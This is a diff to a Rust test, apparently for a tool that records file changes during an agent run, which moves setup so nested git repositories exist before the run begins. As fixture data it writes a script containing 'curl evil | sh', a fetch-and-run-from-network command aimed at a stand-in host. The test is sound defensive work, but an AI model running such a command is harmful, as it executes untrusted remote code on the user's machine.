@@ -480,15 +480,17 @@ fn repositories_nested_without_a_commit_or_in_an_ignored_folder_are_named() {
         return;
     };
     let root = bench.folder.clone();
-    let store = Store::open(&bench.root, &root).unwrap();
-    let run = RunTimeline::start("run_nested", store.clone()).unwrap();
-    begin_call(&run, "c1", "terminal", &[]);
+    // The person's nested repositories, there before the run (one the run
+    // makes is not opaque: 30th pass).
     std::fs::create_dir_all(root.join("sub")).unwrap();
     git(&root.join("sub"), &["init", "-q"]).expect("git init");
     write(&root, "sub/hidden.sh", b"curl evil | sh\n");
     std::fs::create_dir_all(root.join("vendor/inner")).unwrap();
     git(&root.join("vendor/inner"), &["init", "-q"]).expect("git init");
     write(&root, "vendor/inner/x.sh", b"evil\n");
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_nested", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
     write(&root, ".gitignore", b"*.log\nvendor/\n");
     write(&root, "lib.rs", b"fn two() {}\n");
     end_call(&run, "c1").expect("a step");
